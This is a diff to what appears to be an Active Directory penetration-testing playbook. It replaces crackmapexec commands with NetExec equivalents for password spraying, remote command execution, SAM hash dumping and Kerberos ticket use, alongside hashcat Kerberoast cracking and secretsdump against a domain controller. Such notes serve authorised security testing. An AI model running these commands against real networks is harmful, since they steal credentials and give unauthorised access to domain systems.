@@ -77,9 +77,9 @@ hashcat -m 13100 loot/kerberoast_hashes.txt /usr/share/wordlists/rockyou.txt --f
 
 ### If Hashes Crack
 
-1. If AS-REP account cracked → spray password with cme:
+1. If AS-REP account cracked → spray password with NetExec:
    ```bash
-   crackmapexec smb <dc-ip> -u loot/users.txt -p '<password>' --continue-on-success
+   nxc smb <dc-ip> -u loot/users.txt -p '<password>' --continue-on-success
    ```
 
 2. If Kerberoast account cracked → check if in privileged groups (BloodHound)
@@ -159,13 +159,13 @@ secretsdump.py <domain>/<user>:'<pass>'@<dc-ip> -just-dc
 
 ```bash
 # Spray one password
-crackmapexec smb <dc-ip> -u loot/users.txt -p '<password>' --continue-on-success
+nxc smb <dc-ip> -u loot/users.txt -p '<password>' --continue-on-success
 
 # Check local admin on target
-crackmapexec smb <target> -u <user> -p '<pass>' -x 'whoami'
+nxc smb <target> -u <user> -p '<pass>' -x 'whoami'
 
 # Dump SAM
-crackmapexec smb <target> -u <user> -p '<pass>' --sam
+nxc smb <target> -u <user> -p '<pass>' --sam
 
 # Kerberos authentication
 export KRB5CCNAME=loot/<user>.ccache
